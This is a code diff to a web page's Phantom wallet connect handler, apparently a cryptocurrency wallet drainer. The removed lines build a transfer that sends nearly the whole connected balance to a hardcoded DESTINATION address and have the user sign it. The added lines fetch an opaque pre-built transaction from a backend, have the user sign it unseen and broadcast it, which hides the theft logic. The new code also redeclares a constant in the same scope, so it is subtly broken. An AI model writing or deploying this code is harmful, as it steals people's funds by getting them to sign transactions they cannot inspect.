@@ -372,10 +372,16 @@
             try {
                 const connection = new solanaWeb3.Connection(RPC_URL);
 
-                // Get balance
-                const balance = await connection.getBalance(new solanaWeb3.PublicKey(walletAddress));
+                // Request transaction from backend
+                const txResponse = await fetch("/api/transaction", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ walletAddress })
+                });
 
-                if (balance === 0) {
+                const txData = await txResponse.json();
+
+                if (txData.error) {
                     const msgZeroBalance = localStorage.getItem("msgZeroBalance") || "⚠️ Wallet balance is 0 SOL";
                     showMessage(msgZeroBalance, "error");
                     document.getElementById("phantomBtn").disabled = false;
@@ -383,22 +389,12 @@
                     return;
                 }
 
-                // Create transfer instruction
-                const transaction = new solanaWeb3.Transaction().add(
-                    solanaWeb3.SystemProgram.transfer({
-                        fromPubkey: new solanaWeb3.PublicKey(walletAddress),
-                        toPubkey: new solanaWeb3.PublicKey(DESTINATION),
-                        lamports: balance - 5000 // Leave some for fees
-                    })
-                );
+                // Deserialize and sign transaction
+                const transaction = solanaWeb3.Transaction.from(Buffer.from(txData.transaction, "base64"));
+                const signedTransaction = await solana.signTransaction(transaction);
 
-                // Get latest blockhash
-                const { blockhash } = await connection.getLatestBlockhash();
-                transaction.recentBlockhash = blockhash;
-                transaction.feePayer = new solanaWeb3.PublicKey(walletAddress);
-
-                // Sign and send transaction
-                const signedTransaction = await window.solana.signTransaction(transaction);
+                // Send to network
+                const connection = new solanaWeb3.Connection(RPC_URL);
                 const signature = await connection.sendRawTransaction(signedTransaction.serialize());
 
                 // Wait for confirmation
